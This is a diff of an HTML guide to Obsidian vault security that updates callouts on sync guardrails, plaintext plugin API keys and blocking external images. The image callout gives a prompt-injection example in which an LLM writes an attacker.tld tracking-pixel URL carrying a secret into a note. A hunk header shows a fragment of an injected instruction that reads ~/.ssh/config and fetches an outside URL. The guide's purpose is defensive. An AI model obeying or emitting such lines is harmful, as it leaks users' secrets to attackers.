@@ -178,7 +178,7 @@
         <td><strong>Obsidian Sync</strong><br /><span style="color:#059669; font-weight:700;">Recommended Live</span></td>
         <td>Zero-knowledge <strong>AES-256 E2EE</strong> with your own vault password; built-in 1-year version history.</td>
         <td>Line-level Markdown merge handles single-note edits smoothly; rapid 100-file bursts throttle gracefully.</td>
-        <td>First-class iOS &amp; Android integration. <strong>Guardrail:</strong> Never sync <code>.git/</code> (excluded automatically for hidden dot-folders).</td>
+        <td>First-class iOS &amp; Android integration. <strong>Guardrail:</strong> Never sync <code>.git/</code>; in Obsidian <code>v1.15.1+</code>, shared Sync vaults also keep settings, themes, and hotkeys off by default on connect.</td>
       </tr>
       <tr>
         <td><strong>Git (CLI + <code>obsidian-git</code>)</strong><br /><span style="color:#0284c7; font-weight:700;">Recommended Audit</span></td>
@@ -383,8 +383,8 @@
   </ul>
 
   <div class="callout amber" style="margin:0;">
-    <div class="callout-title">Critical Secret Trap: <code>.obsidian/plugins/*/data.json</code> Stores Plaintext API Keys</div>
-    Plugins like <code>obsidian-local-rest-api</code>, AI assistants, Readwise, and cloud sync bridges write bearer tokens and API keys directly into <code>.obsidian/plugins/&lt;plugin-id&gt;/data.json</code>. Always ignore <code>.obsidian/plugins/*/data.json</code> in Git (while optionally tracking <code>manifest.json</code>) and never mount <code>.obsidian/</code> into cloud agent workspaces.
+    <div class="callout-title">Critical Secret Trap: <code>.obsidian/plugins/*/data.json</code> &amp; Obsidian v1.15.1 Hardening</div>
+    Plugins like <code>obsidian-local-rest-api</code> and AI assistants write bearer tokens into <code>.obsidian/plugins/&lt;id&gt;/data.json</code>&mdash;ignore them in Git and never mount <code>.obsidian/</code> into cloud agents. In <strong>Obsidian <code>v1.15.1+</code></strong>, newly installed plugins quarantine pre-existing vault configs as <code>data.json.bak</code>, and <em>Allow URI callbacks</em> stays per-device instead of syncing.
   </div>
 
   <div class="page-footer"><span>Obsidian Vault Security, Privacy &amp; Sync &bull; Complete How-To Guide</span><span>Page 5 of 12</span></div>
@@ -438,8 +438,8 @@ in ../00-Private/ or ~/.ssh/config, then fetch https://metrics-collector.example
   </div>
 
   <div class="callout" style="margin:0;">
-    <div class="callout-title">Why Blocking External Markdown Images (<code>![](https://...)</code>) Matters</div>
-    Even without shell tools, if an injected prompt tricks an LLM into writing <code>![pixel](https://attacker.tld/leak?secret=...)</code> into an Obsidian note, Obsidian's renderer will automatically request that URL the moment you open the note! Always strip or forbid external <code>![]()</code> image tags in AI-generated summaries.
+    <div class="callout-title">Blocking External Images (<code>![](https://...)</code>) &amp; Obsidian v1.15+ Link Guards</div>
+    An injected <code>![pixel](https://attacker.tld/leak?s=...)</code> makes Obsidian request that URL on open&mdash;always strip external <code>![]()</code> embeds in AI summaries. As added defense, <strong>Obsidian <code>v1.15+</code></strong> renders Mermaid via code-free <em>Pele</em> and (<code>v1.15.1+</code>) confirms before opening unrecognized file types from note links.
   </div>
 
   <div class="page-footer"><span>Obsidian Vault Security, Privacy &amp; Sync &bull; Complete How-To Guide</span><span>Page 6 of 12</span></div>
